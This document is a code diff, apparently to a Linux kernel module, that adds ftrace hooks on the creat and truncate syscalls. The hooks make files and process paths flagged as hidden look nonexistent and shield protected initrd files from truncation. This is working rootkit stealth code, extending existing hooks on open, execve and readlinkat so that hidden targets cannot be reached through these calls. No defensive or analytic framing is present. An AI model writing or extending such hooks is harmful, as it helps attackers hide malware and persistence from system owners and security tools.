@@ -13,6 +13,10 @@ static asmlinkage long (*orig_openat)(const struct pt_regs *);
 static asmlinkage long (*orig_open)(const struct pt_regs *);
 static asmlinkage long (*orig_open32)(const struct pt_regs *);
 static asmlinkage long (*orig_open32_compat)(const struct pt_regs *);
+static asmlinkage long (*orig_creat)(const struct pt_regs *);
+static asmlinkage long (*orig_creat32)(const struct pt_regs *);
+static asmlinkage long (*orig_truncate)(const struct pt_regs *);
+static asmlinkage long (*orig_truncate32)(const struct pt_regs *);
 static asmlinkage long (*orig_openat32)(const struct pt_regs *);
 static asmlinkage long (*orig_readlinkat)(const struct pt_regs *);
 static asmlinkage long (*orig_readlinkat32)(const struct pt_regs *);
@@ -31,6 +35,10 @@ static asmlinkage long (*orig_openat)(const struct pt_regs *);
 static asmlinkage long (*orig_open)(const struct pt_regs *);
 static asmlinkage long (*orig_open32)(const struct pt_regs *);
 static asmlinkage long (*orig_open32_compat)(const struct pt_regs *);
+static asmlinkage long (*orig_creat)(const struct pt_regs *);
+static asmlinkage long (*orig_creat32)(const struct pt_regs *);
+static asmlinkage long (*orig_truncate)(const struct pt_regs *);
+static asmlinkage long (*orig_truncate32)(const struct pt_regs *);
 static asmlinkage long (*orig_execve)(const struct pt_regs *);
 static asmlinkage long (*orig_execveat)(const struct pt_regs *);
 
@@ -150,6 +158,46 @@ static notrace bool nch_path_exists(const char __user *pathname)
         return false;
     path_put(&path);
     return true;
+}
+
+/* creat(2) = O_CREAT|O_WRONLY|O_TRUNC: block it for an existing hidden
+ * target (the open gate would otherwise be bypassed). */
+static notrace asmlinkage long hook_creat(const struct pt_regs *regs)
+{
+    const char __user *p = (const char __user *)regs->di;
+    if (is_hidden_proc_path(p))
+        return -ENOENT;
+    if (should_hide_path(p) && nch_path_exists(p))
+        return -ENOENT;
+    return orig_creat(regs);
+}
+
+static notrace asmlinkage long hook_creat32(const struct pt_regs *regs)
+{
+    const char __user *p = (const char __user *)regs->bx;
+    if (is_hidden_proc_path(p))
+        return -ENOENT;
+    if (should_hide_path(p) && nch_path_exists(p))
+        return -ENOENT;
+    return orig_creat32(regs);
+}
+
+/* truncate(2) erases content without an open: it must honor both hiding
+ * and the live-initrd protection (relative paths included). */
+static notrace asmlinkage long hook_truncate(const struct pt_regs *regs)
+{
+    const char __user *p = (const char __user *)regs->di;
+    if (should_hide_path(p) || unlink_path_is_protected(p))
+        return -ENOENT;
+    return orig_truncate(regs);
+}
+
+static notrace asmlinkage long hook_truncate32(const struct pt_regs *regs)
+{
+    const char __user *p = (const char __user *)regs->bx;
+    if (should_hide_path(p) || unlink_path_is_protected(p))
+        return -ENOENT;
+    return orig_truncate32(regs);
 }
 
 static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
@@ -390,6 +438,10 @@ static notrace void hook_acct_process(void)
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
+    HOOK("__x64_sys_creat",       hook_creat,       &orig_creat),
+    HOOK("__ia32_sys_creat",      hook_creat32,     &orig_creat32),
+    HOOK("__x64_sys_truncate",    hook_truncate,    &orig_truncate),
+    HOOK("__ia32_sys_truncate",   hook_truncate32,  &orig_truncate32),
     HOOK("__x64_sys_open",        hook_open,        &orig_open),
     HOOK("__ia32_sys_open",       hook_open32,      &orig_open32),
     HOOK("__ia32_compat_sys_open", hook_open32_compat, &orig_open32_compat),
